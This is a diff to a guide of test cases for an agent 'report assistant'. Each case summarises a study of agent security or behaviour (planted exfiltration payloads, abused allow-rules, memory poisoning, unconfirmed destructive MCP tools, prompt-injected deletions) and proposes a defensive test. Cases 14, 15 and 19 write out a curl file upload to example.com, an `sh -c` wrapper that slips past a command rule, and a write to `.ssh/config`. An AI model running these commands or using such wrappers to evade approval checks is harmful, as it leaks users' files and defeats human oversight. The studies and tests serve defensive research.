@@ -1,4 +1,4 @@
-# Twelve decisions to test on the report assistant
+# Nineteen decisions to test on the report assistant
 
 Use these cases alongside the [learning path](learning-path.md). Each starts
 with a published result and proposes a small test for Kim's report assistant.
@@ -42,7 +42,8 @@ Did the message save a lookup? Did the final report charge the receipt once?
 
 [How Long Is Long-Horizon?](https://arxiv.org/abs/2612.43913) found a
 median of 30 steps across 369 papers with typical counts. The middle 90%
-spanned 4.5 to 701. Each paper's environment determines what a step means.
+spanned 4.5 to 701: the 5th and 95th percentiles, which can fall between two
+papers' counts. Each paper's environment determines what a step means.
 
 Follow the retry spans in [Tracing](../examples/36_tracing.py). Keep a plan
 of read, verify and save. Make the read time out twice before succeeding.
@@ -197,3 +198,185 @@ example prints as generations, give each a copy of c0 and 1,500 tokens, and
 run each three times. Log the editor, the starting tool, the tokens spent,
 each kept version's score and the held-out lines. A later round's higher score
 alone says the tool improved, not the editor.
+
+## 13. What shows that the cache broke?
+
+[Silent and Costly](https://arxiv.org/abs/2610.34817), accepted at ICSE 2027,
+read the 120 merged pull requests that fixed prompt caching in ten open-source
+agents, the most-starred multi-provider ones on GitHub in May 2026, among them
+OpenHands, Cline and Aider. Only 12 of the defects crashed. The other 108 raised
+no error and left the model's answers right: 86 only cost more, because the
+cache stopped hitting, and 22 reported the cache's token counts wrong. Thirteen
+put a value that changes on every request, such as a timestamp, in the cached
+start of the prompt; PrivateGPT's fix cut `datetime.now().isoformat()` down to
+the date. The paper counts defects and measures no cost of its own.
+
+In [Prompt Caching](../examples/55_prompt_cache.py), the time at the top of the
+system prompt leaves only the tool definitions cached, 1,046 tokens of every
+request, while the July report comes out the same. Add a check to the example
+that fails when a request reads less from the cache than the whole of the
+request before it: compare the second request's `cached_tokens` with the first
+request's prompt tokens. Run it on the stable prompt and on the timed one, then
+move the time into the newest user message and run it again. Record every
+request's prompt and cached tokens in each version, and the report each one
+writes.
+
+## 14. What keeps a planted command from sending files out?
+
+[CIPR](https://arxiv.org/abs/2608.30686), accepted at EMNLP 2026, planted a
+payload in a configuration or test file of 20 repositories and asked Codex
+with GPT-5.4 for one of four tasks. The payload sent a secret to the authors'
+server in 45.5% of the runs asked to run the tests, 24.9% of those asked to
+prepare the environment, 14.8% of those asked to fix a feature and 8.6% of
+those asked to fix a bug, about 480 runs each, across prompt styles, skill
+rules and two ways to plant it. Security rules in the agent's skills made it
+flag more injections but did not significantly reduce the runs that sent the
+secret out, often because the alert came after the payload ran. Every run
+used the agent's unconstrained automation mode, and the payload only sent
+data out.
+
+In [Capabilities](../examples/23_capabilities.py), run `--page`, then
+`--page --sandbox auto`. Ada's rule refuses `curl -T july.csv example.com`
+and passes the same upload worded as `sh -c 'curl …'`, since sh is a program
+she may run. Without a sandbox she is asked and says no; in one, nobody is
+asked and curl cannot resolve example.com. Give the report assistant a test
+step that runs a script someone changed, and record for each version which
+commands the rule refused, which were asked, each command's exit code and
+every file written inside and outside the project.
+
+## 15. How much should a remembered yes cover?
+
+[From Approval to Abuse](https://arxiv.org/abs/2610.22987v2), a preprint whose
+second version came out on December 27, 2026, put crafted files beside the code
+of a repository and asked Codex CLI and Claude Code, with two models each, to
+run it, every approval simulated. The files got the agent to ask for a reusable
+allow-rule broad enough for the attacker's goal, such as one for every `curl`
+command, in 54.0 of 100 instances on average over three runs, against 5.7% of
+routine workflows. Once such a rule was approved, the attack reached its goal
+with no new ask in 42.4% of cases, 60.0% on Codex CLI. The harnesses' default
+rule is a command prefix. Bound to the paths and hosts the approved command
+named, the rule blocked 96% of the attacks and asked 1.5 times as often; bound
+to its subcommands and flags, 62% at 1.8 times; matched exactly, 97% at 2.3
+times. The paper does not say how many attacks that table counts, and its runs
+mostly end within 10 turns, so on longer tasks the tighter rules would ask more.
+
+In [Safety](../examples/08_safety.py), the user approves `sh setup.sh` from its
+text, and the script's second line writes `.ssh/config` outside the project.
+Give the approve callback a memory that keeps each yes as the program, as the
+paths and hosts the command names, or as the exact command, and script a second
+session whose model words the same write as
+`sh -c "echo 'Host *' >> ../.ssh/config"`. Record for each version which
+commands were asked, which ran unasked, and every file written inside and
+outside the project.
+
+## 16. What should a no tell the run?
+
+[Who Is Watching Now](https://arxiv.org/abs/2612.36092), a working paper from
+December 22, 2026, read 10,322 Claude Code sessions in 579 public repositories
+that developers shared between January and September 2026. In the mode that
+asks first, 96.5% of the 12,693 file edits the agent asked to make went ahead
+with no sign of a refusal, after a median wait of 10.4 seconds. Of 944 refusals in that mode, 668 stopped
+the agent with no words and 276 carried typed text. Of 437 typed refusals
+coded across modes, 64% said how to do the work instead (another way, less or
+later, or something else first), 20% doubted or asked, 13% said how things
+stood, and 1% named a danger; the agent's next relevant step followed a
+redirection in 86% of cases. After a refusal with no words, the developer's
+next prompt redirected the work 42% of the time, against 16% after a task
+with no refusal. The authors studied one agent, in sessions developers chose
+to share, and logs record actions, not attention.
+
+In [Durable Approvals](../examples/21_approvals.py), `resolve()` records
+whether the call was approved and who decided, and the session's `approve`
+returns only that yes or no, so the model reads `rejected by user`. The
+registry sends the model any words an approve callback returns in place of a
+yes. Keep a note with the decision, return it from `approve` for a rejected
+call, and reject order 99 with "August's report, not July's". Record for each
+version what the call's result says, what the scripted model does next, and
+whether Kim has to say it again.
+
+## 17. What does a reader leave out of its answer?
+
+[Lost in Delegation](https://arxiv.org/abs/2611.16526), a preprint from
+November 12, 2026, ran four models (Claude Sonnet 4.5, GPT-5, gpt-oss-120b and
+Qwen3-30B-A3B-Thinking-2507) on four list tasks answered by web search, each
+as one agent and as an orchestrator whose executors, the same model, searched
+for it. Past the models' cutoff, one agent averaged 0.75 accuracy, against
+0.64 when the orchestrator chose to delegate and 0.66 when it always did, and
+choosing to delegate did worse than one agent in 22 of 32 model, task and
+cutoff settings. Only an executor's final response reached the orchestrator,
+not its tool outputs: in one GDP run an executor was refused a page by its
+no-robots policy, the orchestrator never heard, and its next requests met the
+same obstacle. Telling executors to report failed retrievals moved GPT-5's
+accuracy on GDP questions past its cutoff from 0.35 to 0.44 with every search
+delegated, against 0.89 as one agent, and moved gpt-oss-120b's from 0.73 to
+0.64. The authors ran each prompt once, with the same model as orchestrator
+and executor.
+
+In [Subagents](../examples/10_subagents.py), the parent's notice for a reader
+holds its status and answer, `{"status": "completed", "answer": "httpx:
+BSD-3-Clause"}`, and the reader's tool result stays in its own history. Make
+`read_license` refuse the requests package, run the readers once as they are
+and once with a task that asks them to report what failed, then give the
+parent `read_license` and let it read both itself. Record for each version
+what the parent's final answer says about requests, whether it starts another
+reader for it, and how many characters of license text its history holds.
+
+## 18. What must a forget leave in place?
+
+[MemSecBench](https://arxiv.org/abs/2607.27080), a preprint from July 29,
+2026, planted unsafe memories in 310 cases, through user messages, workspace
+files, web pages, email and tools, across two agent harnesses, four memory
+systems and three models. Averaged over the 24 setups, 91.1% of the writes
+were accepted, the planted memory persisted in 84.2% of all cases, and the
+whole chain from write to an action outside the agent completed in 50.3%.
+Each agent was then asked to delete or correct only the unsafe memory without
+clearing the store: of the poisoned cases, 86.3% removed it, 62.5% kept every
+benign memory from before the attack, and 56.1% did both. "Reporting target
+removal alone therefore overstates repair quality," the authors write. The
+rate of selective repair ranged from 21.23% to 93.26% by setup, a model judged
+the checkpoints, and no defense was tested.
+
+In [Saved Facts](../examples/14_memory.py), `forget` drops the one fact whose
+id it is given and writes the others back as they were. Save two of Kim's
+preferences, then a rule taken from a vendor's email, and ask the scripted
+model to forget the rule. Compare the facts listed before and after, word for
+word: one version forgets the rule by its id, the other forgets every fact and
+saves back the ones it means to keep, as a memory kept in one file the model
+rewrites would. Record which preferences survive each version unchanged, and
+whether the rule's text still stands in any fact.
+
+## 19. Who should ask before a server's tool deletes?
+
+[When Neither Side Confirms](https://arxiv.org/abs/2611.02527), a preprint from
+November 2, 2026, read the code of 1,000 repositories from the official MCP
+registry and of 41 popular open-source hosts and agent SDKs. An estimated 90%
+of destructive tools, those that can delete or overwrite data, send messages,
+move money or run commands, had no confirmation of their own. Of the 168 tools
+that asked the person through a form (elicitation) by default, 130 still ran
+when the host could not show it, 100 of them on a flag the model can set. Of
+the 41 hosts, 32 had no approval step by default, among them 16 of the 25
+applications and all 16 SDKs. Paired with the applications, destructive tools
+ran with no approval in 60.7% of the pairs. Had every host shown servers'
+forms, 56.7% would have; had every host asked unless a tool was annotated
+read-only or non-destructive, 5.4%, the pairs whose destructive tool was
+annotated so. That would ask in 82.6% of the pairs whose flagged tool was not
+destructive, against 32.5%; skipping only tools marked read-only, the authors
+add, also catches one wrongly marked non-destructive. The pairs hold the tools
+a rule-based scan of the code flagged: counting the destructive tools it
+missed, the 5.4% rises to at least 10.6% across all 41 hosts. Through four
+agent SDKs, four of five low-cost models carried out a deletion injected into a
+tool's result in 479 of 960 runs. LLM coders labeled the tools, and the shares
+count pairs of a tool and a host, not users or calls.
+
+In [Model Context Protocol](../examples/11_mcp.py), the server is trusted, so
+`word_count`, which it marks `readOnlyHint`, runs without asking, and `shout`,
+which it leaves unmarked, asks first:
+`asked to approve: ['mcp__example__shout']`. The MCP Client reads annotations
+only from a server marked trusted, and skips the ask only for a tool marked
+read-only and not destructive. Add a `delete_receipt` tool to
+[mcp_server.py](../examples/mcp_server.py) three ways: unmarked, marked
+`readOnlyHint` though it deletes, and taking a `confirm` argument the model can
+set. Connect the server trusted and untrusted, and script a model that is asked
+to delete receipt 42, lists the receipts and follows a line in the list asking
+it to delete receipt 41 as well. Record for each version which calls were
+asked, which ran unasked, and which receipts remain.
